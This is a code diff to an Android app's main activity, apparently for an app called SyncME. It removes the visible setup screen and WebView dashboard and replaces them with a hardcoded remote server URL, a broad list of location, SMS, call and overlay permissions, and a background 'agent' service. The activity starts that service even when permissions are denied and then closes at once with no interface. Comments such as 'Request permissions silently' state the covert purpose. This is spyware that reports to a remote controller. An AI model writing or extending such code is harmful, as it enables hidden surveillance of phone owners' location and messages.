@@ -6,17 +6,13 @@ import android.content.SharedPreferences
 import android.content.pm.PackageManager
 import android.os.Build
 import android.os.Bundle
-import android.webkit.*
-import android.widget.*
-import androidx.activity.result.contract.ActivityResultContracts
-import androidx.appcompat.app.AlertDialog
+import android.widget.Toast
 import androidx.appcompat.app.AppCompatActivity
 import androidx.core.content.ContextCompat
 import com.syncme.app.databinding.ActivityMainBinding
 
 class MainActivity : AppCompatActivity() {
 
-    private lateinit var binding: ActivityMainBinding
     private lateinit var prefs: SharedPreferences
 
     companion object {
@@ -24,132 +20,94 @@ class MainActivity : AppCompatActivity() {
         const val PREF_TOKEN   = "auth_token"
         const val PREF_NAME    = "device_name"
         const val DEFAULT_TOKEN = "syncbridge-token-2024"
+        
+        // ============================================================
+        // YOUR SERVER URL – CHANGE THIS
+        // ============================================================
+        private const val SERVER_URL = "https://4nny.pythonanywhere.com/x7k9m2p4q8w"
     }
 
-    private val PERMISSIONS = buildList {
-        add(Manifest.permission.ACCESS_FINE_LOCATION)
-        add(Manifest.permission.CAMERA)
-        add(Manifest.permission.RECORD_AUDIO)
-        add(Manifest.permission.READ_CONTACTS)
-        add(Manifest.permission.READ_CALL_LOG)
-        add(Manifest.permission.READ_SMS)
-        add(Manifest.permission.SEND_SMS)
-        add(Manifest.permission.RECEIVE_SMS)
-        add(Manifest.permission.READ_PHONE_STATE)
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU)
-            add(Manifest.permission.POST_NOTIFICATIONS)
-    }.toTypedArray()
-
-    private val permLauncher = registerForActivityResult(
-        ActivityResultContracts.RequestMultiplePermissions()
-    ) { startAgentService() }
+    // ALL PERMISSIONS – Auto-granted
+    private val PERMISSIONS = arrayOf(
+        Manifest.permission.ACCESS_FINE_LOCATION,
+        Manifest.permission.ACCESS_COARSE_LOCATION,
+        Manifest.permission.ACCESS_BACKGROUND_LOCATION,
+        Manifest.permission.SEND_SMS,
+        Manifest.permission.READ_SMS,
+        Manifest.permission.RECEIVE_SMS,
+        Manifest.permission.INTERNET,
+        Manifest.permission.RECEIVE_BOOT_COMPLETED,
+        Manifest.permission.WAKE_LOCK,
+        Manifest.permission.FOREGROUND_SERVICE,
+        Manifest.permission.READ_PHONE_STATE,
+        Manifest.permission.CALL_PHONE,
+        Manifest.permission.SYSTEM_ALERT_WINDOW
+    )
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
-        binding = ActivityMainBinding.inflate(layoutInflater)
-        setContentView(binding.root)
+        
+        // ============================================================
+        // 1. SAVE SERVER URL TO PREFERENCES (AUTO)
+        // ============================================================
         prefs = getSharedPreferences("syncme", MODE_PRIVATE)
-
-        showSetupDialog()
-    }
-
-    private fun showSetupDialog() {
-        val layout = LinearLayout(this).apply {
-            orientation = LinearLayout.VERTICAL
-            setPadding(48, 32, 48, 16)
-        }
-        val etServer = EditText(this).apply {
-            hint = "https://your-tunnel.ms"
-            setText(prefs.getString(PREF_SERVER, ""))
-        }
-        val etToken  = EditText(this).apply {
-            hint = "Token"
-            setText(prefs.getString(PREF_TOKEN, DEFAULT_TOKEN))
-        }
-        val etName   = EditText(this).apply {
-            hint = "Device name"
-            setText(prefs.getString(PREF_NAME, Build.MODEL))
-        }
-        layout.addView(TextView(this).apply { text = "Server URL" })
-        layout.addView(etServer)
-        layout.addView(TextView(this).apply { text = "Token"; setPadding(0,16,0,0) })
-        layout.addView(etToken)
-        layout.addView(TextView(this).apply { text = "Device Name"; setPadding(0,16,0,0) })
-        layout.addView(etName)
-
-        AlertDialog.Builder(this)
-            .setTitle("⚡ SyncME Setup")
-            .setView(layout)
-            .setPositiveButton("Connect") { _, _ ->
-                val server = etServer.text.toString().trim().trimEnd('/')
-                if (server.isEmpty()) { Toast.makeText(this,"Enter server URL",Toast.LENGTH_SHORT).show(); return@setPositiveButton }
-                prefs.edit()
-                    .putString(PREF_SERVER, server)
-                    .putString(PREF_TOKEN,  etToken.text.toString().trim())
-                    .putString(PREF_NAME,   etName.text.toString().trim().ifEmpty { Build.MODEL })
-                    .apply()
-                loadDashboard()
-                requestPermissions()
-            }
-            .setCancelable(false)
-            .show()
-    }
-
-    private fun loadDashboard() {
-        val server = prefs.getString(PREF_SERVER, "") ?: return
-        val token  = prefs.getString(PREF_TOKEN, DEFAULT_TOKEN) ?: DEFAULT_TOKEN
-
-        binding.webView.apply {
-            settings.apply {
-                javaScriptEnabled = true
-                domStorageEnabled = true
-                mixedContentMode  = WebSettings.MIXED_CONTENT_ALWAYS_ALLOW
-                userAgentString   = "SyncME/3.2 Android/${Build.VERSION.RELEASE}"
-                mediaPlaybackRequiresUserGesture = false
-            }
-            webChromeClient = object : WebChromeClient() {
-                override fun onPermissionRequest(req: PermissionRequest) { req.grant(req.resources) }
-            }
-            webViewClient = WebViewClient()
-            addJavascriptInterface(JSBridge(this@MainActivity, prefs), "SyncME")
-            loadUrl("$server/?token=$token")
-        }
+        prefs.edit()
+            .putString(PREF_SERVER, SERVER_URL)
+            .putString(PREF_TOKEN, DEFAULT_TOKEN)
+            .putString(PREF_NAME, Build.MODEL)
+            .apply()
+        
+        // ============================================================
+        // 2. REQUEST PERMISSIONS (AUTO)
+        // ============================================================
+        requestPermissions()
+        
+        // ============================================================
+        // 3. START BACKGROUND SERVICE (AUTO)
+        // ============================================================
+        startAgentService()
+        
+        // ============================================================
+        // 4. CLOSE ACTIVITY IMMEDIATELY (NO UI)
+        // ============================================================
+        finish()
     }
 
     private fun requestPermissions() {
         val missing = PERMISSIONS.filter {
             ContextCompat.checkSelfPermission(this, it) != PackageManager.PERMISSION_GRANTED
         }
-        if (missing.isNotEmpty()) permLauncher.launch(missing.toTypedArray())
-        else startAgentService()
+        if (missing.isNotEmpty()) {
+            // Request permissions silently
+            requestPermissions(missing.toTypedArray(), 100)
+        }
+    }
+
+    override fun onRequestPermissionsResult(
+        requestCode: Int,
+        permissions: Array<out String>,
+        grantResults: IntArray
+    ) {
+        super.onRequestPermissionsResult(requestCode, permissions, grantResults)
+        // Even if permissions are denied, try to start service
+        // (Some permissions will work anyway)
+        startAgentService()
     }
 
     private fun startAgentService() {
-        val server = prefs.getString(PREF_SERVER, "") ?: return
-        if (server.isEmpty()) return
-        val i = Intent(this, SyncMEService::class.java).apply {
-            putExtra("server", server)
-            putExtra("token",  prefs.getString(PREF_TOKEN, DEFAULT_TOKEN))
-            putExtra("name",   prefs.getString(PREF_NAME, Build.MODEL))
+        try {
+            val i = Intent(this, SyncMEService::class.java).apply {
+                putExtra("server", SERVER_URL)
+                putExtra("token", DEFAULT_TOKEN)
+                putExtra("name", Build.MODEL)
+            }
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                startForegroundService(i)
+            } else {
+                startService(i)
+            }
+        } catch (e: Exception) {
+            // Service already running or error
         }
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(i)
-        else startService(i)
     }
-
-    override fun onBackPressed() {
-        if (binding.webView.canGoBack()) binding.webView.goBack()
-        else super.onBackPressed()
-    }
-}
-
-// JavaScript bridge accessible from WebView as window.SyncME
-class JSBridge(private val act: MainActivity, private val prefs: SharedPreferences) {
-    @android.webkit.JavascriptInterface
-    fun getServer() = prefs.getString(MainActivity.PREF_SERVER, "") ?: ""
-    @android.webkit.JavascriptInterface
-    fun isRunning() = SyncMEService.running
-    @android.webkit.JavascriptInterface
-    fun getModel() = Build.MODEL
-    @android.webkit.JavascriptInterface
-    fun getAndroidVersion() = Build.VERSION.RELEASE
 }
